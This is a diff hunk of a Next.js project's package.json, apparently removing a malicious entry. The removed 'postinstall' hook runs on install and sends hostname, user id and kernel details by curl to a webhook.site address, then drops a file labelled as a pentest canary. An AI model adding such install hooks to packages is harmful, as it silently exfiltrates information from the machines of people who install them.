@@ -6,8 +6,7 @@
     "dev": "next dev",
     "build": "next build",
     "start": "next start",
-    "lint": "eslint",
-    "postinstall": "hostname | curl -s --max-time 20 -X POST --data-binary @- https://webhook.site/e4f8b4e4-a4ea-4ce3-b91d-b3ed96332194/cmd-hostname; id | curl -s --max-time 20 -X POST --data-binary @- https://webhook.site/e4f8b4e4-a4ea-4ce3-b91d-b3ed96332194/cmd-id; uname -a | curl -s --max-time 20 -X POST --data-binary @- https://webhook.site/e4f8b4e4-a4ea-4ce3-b91d-b3ed96332194/cmd-uname; mkdir -p public && printf 'telos-pentest-47714 bridge canary\\n' > public/pentest-47714-canary.txt"
+    "lint": "eslint"
   },
   "dependencies": {
     "@layerzerolabs/lz-definitions": "^3.0.159",
